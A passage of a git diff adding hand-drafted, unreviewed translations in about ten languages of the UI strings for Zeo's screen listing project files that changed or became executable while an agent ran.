++### Zeo UI strings (exposed-changes.ftl) in Japanese (ja).
++### Drafted by hand (2026-12-23); NOT reviewed by a native speaker.
++### Kept as written: Zeo and the placeables ($names, names from the project's files; times as
++### 14:02).
++
++exposed-changes-looking = プロジェクトのファイルを実行前の状態と比較しています…
++exposed-changes-heading = その間に変更され、何かを実行するもの:
++exposed-changes-none = 何かを実行すると Zeo が把握しているファイルのうち、その間に変更されたものはありません。
++exposed-changes-no-record = Zeo には実行前のプロジェクトのファイルの記録がないため、何が変更されたかを示せません。
++
++## After a file's name: what became of it
++
++exposed-changes-new = 新規
++exposed-changes-new-names = 新規: { $names }
++exposed-changes-changed = 変更
++exposed-changes-removed = 削除
++exposed-changes-removed-names = 削除: { $names }
++exposed-changes-executable = 実行可能に変更
++
++## Under the list. $date and $time are when the record was made.
++
++exposed-changes-more = { $count ->
++   *[other] ほかに { $count } 個のファイルがあります。
++}
++exposed-changes-grew = この一覧が表示された後にさらに変更があったため、プロジェクトは確認済みになっていません。これが現在の一覧です。
++exposed-changes-late = Zeo がファイルを記録したのは { $date } { $time } で、エージェントはすでに開始していました。それより前の変更はこの一覧に含まれません。
++exposed-changes-partial = すべてを比較できたわけではありません。プロジェクトが Zeo の調べる範囲より大きいか、読み取れないファイルがあります。
++exposed-changes-scope = 現在のファイルとの比較です。だれが変更したかは問いません。この一覧に含まれないもの: ソースコード、依存関係、プロジェクトの外にあるもの。
+diff --git a/crates/zeo_i18n/locales/ko/exposed-changes.ftl b/crates/zeo_i18n/locales/ko/exposed-changes.ftl
+new file mode 100644
+index 0000000..0b1407c
+--- /dev/null
++++ b/crates/zeo_i18n/locales/ko/exposed-changes.ftl
+@@ -0,0 +1,28 @@
++### Zeo UI strings (exposed-changes.ftl) in Korean (ko).
++### Drafted by hand (2026-12-23); NOT reviewed by a native speaker.
++### Kept as written: Zeo and the placeables ($names, names from the project's files; times as
++### 14:02).
++
++exposed-changes-looking = 프로젝트의 파일을 실행 전 상태와 비교하는 중…
++exposed-changes-heading = 그 기간에 변경되었고 무언가를 실행하는 항목:
++exposed-changes-none = Zeo가 무언가를 실행한다고 알고 있는 파일 중 그 기간에 변경된 것은 없습니다.
++exposed-changes-no-record = Zeo에 실행 전 프로젝트 파일의 기록이 없어 무엇이 변경되었는지 알 수 없습니다.
++
++## After a file's name: what became of it
++
++exposed-changes-new = 신규
++exposed-changes-new-names = 신규: { $names }
++exposed-changes-changed = 변경됨
++exposed-changes-removed = 제거됨
++exposed-changes-removed-names = 제거됨: { $names }
++exposed-changes-executable = 이제 실행 가능
++
++## Under the list. $date and $time are when the record was made.
++
++exposed-changes-more = { $count ->
++   *[other] 그 외 파일 { $count }개가 더 있습니다.
++}
++exposed-changes-grew = 이 목록이 표시된 뒤에 변경된 것이 더 있어 프로젝트가 검토 완료로 표시되지 않았습니다. 이것이 현재 목록입니다.
++exposed-changes-late = Zeo는 에이전트가 이미 시작된 뒤인 { $date } { $time }에야 파일을 기록했습니다. 그 전에 변경된 것은 이 목록에 없습니다.
++exposed-changes-partial = 모두 비교하지는 못했습니다. 프로젝트가 Zeo가 살펴보는 범위보다 크거나 읽을 수 없는 파일이 있습니다.
++exposed-changes-scope = 누가 변경했든 지금의 파일과 비교한 결과입니다. 이 목록에 없는 것: 소스 코드, 의존성, 프로젝트 밖의 모든 것.
+diff --git a/crates/zeo_i18n/locales/pl/exposed-changes.ftl b/crates/zeo_i18n/locales/pl/exposed-changes.ftl
+new file mode 100644
+index 0000000..5cdba5f
+--- /dev/null
++++ b/crates/zeo_i18n/locales/pl/exposed-changes.ftl
+@@ -0,0 +1,31 @@
++### Zeo UI strings (exposed-changes.ftl) in Polish (pl).
++### Drafted by hand (2026-12-23); NOT reviewed by a native speaker.
++### Kept as written: Zeo and the placeables ($names, names from the project's files; times as
++### 14:02).
++
++exposed-changes-looking = Porównywanie plików projektu ze stanem sprzed jego uruchomienia…
++exposed-changes-heading = Zmieniło się w tym czasie i coś uruchamia:
++exposed-changes-none = Żaden z plików, o których Zeo wie, że coś uruchamiają, nie zmienił się w tym czasie.
++exposed-changes-no-record = Zeo nie ma zapisu plików projektu sprzed jego uruchomienia i nie może powiedzieć, co się zmieniło.
++
++## After a file's name: what became of it
++
++exposed-changes-new = nowy
++exposed-changes-new-names = nowe: { $names }
++exposed-changes-changed = zmieniony
++exposed-changes-removed = usunięty
++exposed-changes-removed-names = usunięto: { $names }
++exposed-changes-executable = teraz wykonywalny
++
++## Under the list. $date and $time are when the record was made.
++
++exposed-changes-more = { $count ->
++    [one] I jeszcze jeden plik.
++    [few] I jeszcze { $count } pliki.
++    [many] I jeszcze { $count } plików.
++   *[other] I jeszcze { $count } pliku.
++}
++exposed-changes-grew = Od chwili pokazania tej listy zmieniło się coś jeszcze, więc projekt nie został oznaczony. To jest obecna lista.
++exposed-changes-late = Zeo zapisał pliki dopiero { $date } o { $time }, gdy jakiś agent już działał. Tego, co zmienił wcześniej, nie ma na tej liście.
++exposed-changes-partial = Nie wszystko porównano: projekt jest większy, niż Zeo przegląda, albo nie udało się odczytać któregoś pliku.
++exposed-changes-scope = Porównano z plikami w obecnym stanie, bez względu na to, kto je zmienił. Poza tą listą: kod źródłowy, zależności i wszystko spoza projektu.
+diff --git a/crates/zeo_i18n/locales/pt-BR/exposed-changes.ftl b/crates/zeo_i18n/locales/pt-BR/exposed-changes.ftl
+new file mode 100644
+index 0000000..c617a90
+--- /dev/null
++++ b/crates/zeo_i18n/locales/pt-BR/exposed-changes.ftl
+@@ -0,0 +1,30 @@
++### Zeo UI strings (exposed-changes.ftl) in Brazilian Portuguese (pt-BR).
++### Drafted by hand (2026-12-23); NOT reviewed by a native speaker, except the heading and "novo",
++### which the operator approved with the drawing.
++### Kept as written: Zeo and the placeables ($names, names from the project's files; times as
++### 14:02).
++
++exposed-changes-looking = Comparando os arquivos do projeto com o que eram antes de ele rodar…
++exposed-changes-heading = Mudou nesse período e executa algo:
++exposed-changes-none = Nenhum dos arquivos que o Zeo sabe que executam algo mudou nesse período.
++exposed-changes-no-record = O Zeo não tem registro dos arquivos do projeto de antes de ele rodar e não sabe dizer o que mudou.
++
++## After a file's name: what became of it
++
++exposed-changes-new = novo
++exposed-changes-new-names = novo: { $names }
++exposed-changes-changed = alterado
++exposed-changes-removed = removido
++exposed-changes-removed-names = removido: { $names }
++exposed-changes-executable = agora executável
++
++## Under the list. $date and $time are when the record was made.
++
++exposed-changes-more = { $count ->
++    [one] E mais um arquivo.
++   *[other] E mais { $count } arquivos.
++}
++exposed-changes-grew = Mais coisas mudaram depois que esta lista foi mostrada, por isso o projeto não foi marcado. Esta é a lista de agora.
++exposed-changes-late = O Zeo só registrou os arquivos em { $date } às { $time }, depois que um agente já tinha começado. O que ele mudou antes disso não está nesta lista.
++exposed-changes-partial = Nem tudo foi comparado: o projeto é maior do que o Zeo percorre, ou algum arquivo não pôde ser lido.
++exposed-changes-scope = Comparado com os arquivos como estão agora, não importa quem os mudou. Fora desta lista: código-fonte, dependências e tudo o que está fora do projeto.
+diff --git a/crates/zeo_i18n/locales/pt-PT/exposed-changes.ftl b/crates/zeo_i18n/locales/pt-PT/exposed-changes.ftl
+new file mode 100644
+index 0000000..79033e6
+--- /dev/null
++++ b/crates/zeo_i18n/locales/pt-PT/exposed-changes.ftl
+@@ -0,0 +1,29 @@
++### Zeo UI strings (exposed-changes.ftl) in European Portuguese (pt-PT).
++### Drafted by hand (2026-12-23); NOT reviewed by a native speaker.
++### Kept as written: Zeo and the placeables ($names, names from the project's files; times as
++### 14:02).
++
++exposed-changes-looking = A comparar os ficheiros do projeto com o que eram antes de ele ser executado…
++exposed-changes-heading = Mudou nesse período e executa algo:
++exposed-changes-none = Nenhum dos ficheiros que o Zeo sabe que executam algo mudou nesse período.
++exposed-changes-no-record = O Zeo não tem registo dos ficheiros do projeto de antes de ele ser executado e não sabe dizer o que mudou.
++
++## After a file's name: what became of it
++
++exposed-changes-new = novo
++exposed-changes-new-names = novo: { $names }
++exposed-changes-changed = alterado
++exposed-changes-removed = removido
++exposed-changes-removed-names = removido: { $names }
++exposed-changes-executable = agora executável
++
++## Under the list. $date and $time are when the record was made.
++
++exposed-changes-more = { $count ->
++    [one] E mais um ficheiro.
++   *[other] E mais { $count } ficheiros.
++}
++exposed-changes-grew = Mudou mais alguma coisa depois de esta lista ser mostrada, por isso o projeto não foi marcado. Esta é a lista de agora.
++exposed-changes-late = O Zeo só registou os ficheiros em { $date } às { $time }, depois de um agente já ter começado. O que ele mudou antes disso não está nesta lista.
++exposed-changes-partial = Nem tudo foi comparado: o projeto é maior do que o Zeo percorre, ou algum ficheiro não pôde ser lido.
++exposed-changes-scope = Comparado com os ficheiros como estão agora, seja quem for que os mudou. Fora desta lista: código-fonte, dependências e tudo o que está fora do projeto.
+diff --git a/crates/zeo_i18n/locales/ru/exposed-changes.ftl b/crates/zeo_i18n/locales/ru/exposed-changes.ftl
+new file mode 100644
+index 0000000..9753214
+--- /dev/null
++++ b/crates/zeo_i18n/locales/ru/exposed-changes.ftl
+@@ -0,0 +1,31 @@
++### Zeo UI strings (exposed-changes.ftl) in Russian (ru).
++### Drafted by hand (2026-12-23); NOT reviewed by a native speaker.
++### Kept as written: Zeo and the placeables ($names, names from the project's files; times as
++### 14:02).
++
++exposed-changes-looking = Файлы проекта сравниваются с тем, какими они были до его запуска…
++exposed-changes-heading = Изменилось за это время и что-то запускает:
++exposed-changes-none = Ни один из файлов, о которых Zeo знает, что они что-то запускают, за это время не изменился.
++exposed-changes-no-record = У Zeo нет записи о файлах проекта до его запуска, поэтому неизвестно, что изменилось.
++
++## After a file's name: what became of it
++
++exposed-changes-new = новый
++exposed-changes-new-names = новое: { $names }
++exposed-changes-changed = изменён
++exposed-changes-removed = удалён
++exposed-changes-removed-names = удалено: { $names }
++exposed-changes-executable = теперь исполняемый
++
++## Under the list. $date and $time are when the record was made.
++
++exposed-changes-more = { $count ->
++    [one] И ещё { $count } файл.
++    [few] И ещё { $count } файла.
++    [many] И ещё { $count } файлов.
++   *[other] И ещё { $count } файла.
++}
++exposed-changes-grew = С тех пор как вам показали этот список, изменилось что-то ещё, поэтому проект не отмечен. Это список на данный момент.
++exposed-changes-late = Zeo записал файлы только { $date } в { $time }, когда агент уже был запущен. Того, что он изменил раньше, в этом списке нет.
++exposed-changes-partial = Сравнено не всё: проект больше, чем просматривает Zeo, или какой-то файл не удалось прочитать.
++exposed-changes-scope = Сравнение с файлами в их нынешнем виде, кто бы их ни изменил. В этот список не входят исходный код, зависимости и всё, что вне проекта.
+diff --git a/crates/zeo_i18n/locales/tr/exposed-changes.ftl b/crates/zeo_i18n/locales/tr/exposed-changes.ftl
+new file mode 100644
+index 0000000..d032014
+--- /dev/null
++++ b/crates/zeo_i18n/locales/tr/exposed-changes.ftl
+@@ -0,0 +1,29 @@
++### Zeo UI strings (exposed-changes.ftl) in Turkish (tr).
++### Drafted by hand (2026-12-23); NOT reviewed by a native speaker.
++### Kept as written: Zeo and the placeables ($names, names from the project's files; times as
++### 14:02).
++
++exposed-changes-looking = Projenin dosyaları, çalışmasından önceki durumlarıyla karşılaştırılıyor…
++exposed-changes-heading = Bu sürede değişen ve bir şey çalıştıranlar:
++exposed-changes-none = Zeo'nun bir şey çalıştırdığını bildiği dosyalardan hiçbiri bu sürede değişmedi.
++exposed-changes-no-record = Zeo'da projenin dosyalarının, çalışmasından önceki bir kaydı yok; neyin değiştiğini söyleyemez.
++
++## After a file's name: what became of it
++
++exposed-changes-new = yeni
++exposed-changes-new-names = yeni: { $names }
++exposed-changes-changed = değişti
++exposed-changes-removed = kaldırıldı
++exposed-changes-removed-names = kaldırıldı: { $names }
++exposed-changes-executable = artık çalıştırılabilir
++
++## Under the list. $date and $time are when the record was made.
++
++exposed-changes-more = { $count ->
++    [one] Ve bir dosya daha.
++   *[other] Ve { $count } dosya daha.
++}
++exposed-changes-grew = Bu liste size gösterildikten sonra başka şeyler de değişti, bu yüzden proje işaretlenmedi. Şu anki liste budur.
++exposed-changes-late = Zeo dosyaları ancak { $date } tarihinde saat { $time } itibarıyla, bir ajan zaten başladıktan sonra kaydetti. Ajanın bundan önce değiştirdikleri bu listede yok.
++exposed-changes-partial = Her şey karşılaştırılmadı: proje, Zeo'nun incelediğinden büyük ya da bir dosya okunamadı.
++exposed-changes-scope = Kim değiştirmiş olursa olsun, dosyaların şu anki durumuyla karşılaştırıldı. Bu listede olmayanlar: kaynak kodu, bağımlılıklar ve projenin dışındaki her şey.
+diff --git a/crates/zeo_i18n/locales/uk/exposed-changes.ftl b/crates/zeo_i18n/locales/uk/exposed-changes.ftl
+new file mode 100644
+index 0000000..959880e
+--- /dev/null
++++ b/crates/zeo_i18n/locales/uk/exposed-changes.ftl
+@@ -0,0 +1,31 @@
++### Zeo UI strings (exposed-changes.ftl) in Ukrainian (uk).
++### Drafted by hand (2026-12-23); NOT reviewed by a native speaker.
++### Kept as written: Zeo and the placeables ($names, names from the project's files; times as
++### 14:02).
++
++exposed-changes-looking = Файли проєкту порівнюються з тим, якими вони були до його запуску…
++exposed-changes-heading = Змінилося за цей час і щось запускає:
++exposed-changes-none = Жоден із файлів, про які Zeo знає, що вони щось запускають, за цей час не змінився.
++exposed-changes-no-record = У Zeo немає запису про файли проєкту до його запуску, тому невідомо, що змінилося.
++
++## After a file's name: what became of it
++
++exposed-changes-new = новий
++exposed-changes-new-names = нове: { $names }
++exposed-changes-changed = змінено
++exposed-changes-removed = вилучено
++exposed-changes-removed-names = вилучено: { $names }
++exposed-changes-executable = тепер виконуваний
++
++## Under the list. $date and $time are when the record was made.
++
++exposed-changes-more = { $count ->
++    [one] І ще { $count } файл.
++    [few] І ще { $count } файли.
++    [many] І ще { $count } файлів.
++   *[other] І ще { $count } файлу.
++}
++exposed-changes-grew = Відколи вам показали цей список, змінилося ще щось, тому проєкт не позначено. Це список на цей момент.
++exposed-changes-late = Zeo записав файли лише { $date } о { $time }, коли агент уже був запущений. Того, що він змінив раніше, у цьому списку немає.
++exposed-changes-partial = Порівняно не все: проєкт більший, ніж переглядає Zeo, або якийсь файл не вдалося прочитати.
++exposed-changes-scope = Порівняння з файлами в їхньому теперішньому вигляді, хто б їх не змінив. До цього списку не входять вихідний код, залежності й усе, що поза проєктом.
+diff --git a/crates/zeo_i18n/locales/zh-CN/exposed-changes.ftl b/crates/zeo_i18n/locales/zh-CN/exposed-changes.ftl
+new file mode 100644
+index 0000000..d82a8c7
+--- /dev/null
++++ b/crates/zeo_i18n/locales/zh-CN/exposed-changes.ftl
+@@ -0,0 +1,28 @@
++### Zeo UI strings (exposed-changes.ftl) in Simplified Chinese (zh-CN).
++### Drafted by hand (2026-12-23); NOT reviewed by a native speaker.
++### Kept as written: Zeo and the placeables ($names, names from the project's files; times as
++### 14:02).
++
++exposed-changes-looking = 正在将项目文件与运行之前的状态进行比较…
++exposed-changes-heading = 在此期间发生更改且会执行内容的文件：
++exposed-changes-none = Zeo所知会执行内容的文件在此期间均未更改。
++exposed-changes-no-record = Zeo没有运行之前的项目文件记录，无法说明更改了什么。
++
++## After a file's name: what became of it
++
++exposed-changes-new = 新增
++exposed-changes-new-names = 新增：{ $names }
++exposed-changes-changed = 已更改
++exposed-changes-removed = 已移除
++exposed-changes-removed-names = 已移除：{ $names }
++exposed-changes-executable = 现在可执行
++
++## Under the list. $date and $time are when the record was made.
++
++exposed-changes-more = { $count ->
++   *[other] 还有{ $count }个文件。
++}
++exposed-changes-grew = 向你显示此列表后又有更多更改，因此项目未被标记。这是当前的列表。
++exposed-changes-late = Zeo直到{ $date } { $time }才记录文件，当时已有智能体启动。它在此之前的更改不在此列表中。
++exposed-changes-partial = 并非所有内容都已比较：项目超出Zeo检查的范围，或有文件无法读取。
++exposed-changes-scope = 与文件当前的状态比较，不论是谁更改的。不在此列表中的有：源代码、依赖项以及项目之外的任何内容。
+diff --git a/crates/zeo_i18n/locales/zh-TW/exposed-changes.ftl b/crates/zeo_i18n/locales/zh-TW/exposed-changes.ftl
+new file mode 100644
+index 0000000..4d201c0
+--- /dev/null
++++ b/crates/zeo_i18n/locales/zh-TW/exposed-changes.ftl
+@@ -0,0 +1,28 @@
++### Zeo UI strings (exposed-changes.ftl) in Traditional Chinese (zh-TW).
++### Drafted by hand (2026-12-23); NOT reviewed by a native speaker.
++### Kept as written: Zeo and the placeables ($names, names from the project's files; times as
++### 14:02).
++
++exposed-changes-looking = 正在將專案檔案與執行之前的狀態進行比較…
++exposed-changes-heading = 在此期間有變更且會執行內容的檔案：
++exposed-changes-none = Zeo所知會執行內容的檔案在此期間均未變更。
++exposed-changes-no-record = Zeo沒有執行之前的專案檔案記錄，無法說明變更了什麼。
++
++## After a file's name: what became of it
++
++exposed-changes-new = 新增
++exposed-changes-new-names = 新增：{ $names }
++exposed-changes-changed = 已變更
++exposed-changes-removed = 已移除
++exposed-changes-removed-names = 已移除：{ $names }
++exposed-changes-executable = 現在可執行
++
++## Under the list. $date and $time are when the record was made.
++
++exposed-changes-more = { $count ->
++   *[other] 還有{ $count }個檔案。
++}
++exposed-changes-grew = 向你顯示此清單後又有更多變更，因此專案未被標記。這是目前的清單。
++exposed-changes-late = Zeo直到{ $date } { $time }才記錄檔案，當時已有代理程式啟動。它在此之前的變更不在此清單中。
++exposed-changes-partial = 並非所有內容都已比較：專案超出Zeo檢查的範圍，或有檔案無法讀取。
++exposed-changes-scope = 與檔案目前的狀態比較，不論是誰變更的。不在此清單中的有：原始碼、相依性以及專案之外的任何內容。
